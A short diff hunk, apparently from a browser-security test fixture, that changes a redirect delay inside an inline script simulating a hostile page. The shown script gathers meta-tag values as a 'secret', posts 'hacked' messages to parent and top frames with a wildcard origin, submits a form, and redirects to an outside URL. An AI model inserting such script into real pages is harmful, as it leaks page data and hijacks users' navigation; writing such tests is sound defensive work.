@@ -60,7 +60,7 @@ const secret = (doc) => [...doc.querySelectorAll("meta")].map((m) => m.content).
   parent.postMessage({ hacked: 1 }, "*"); top.postMessage({ hacked: 1 }, "*");
   document.querySelector("form").submit();
   log("end", "done");
-  setTimeout(() => { location = "${outside}/self"; }, 300);
+  setTimeout(() => { location = "${outside}/self"; }, 2500);
 })();
 </script></body></html>
 `;
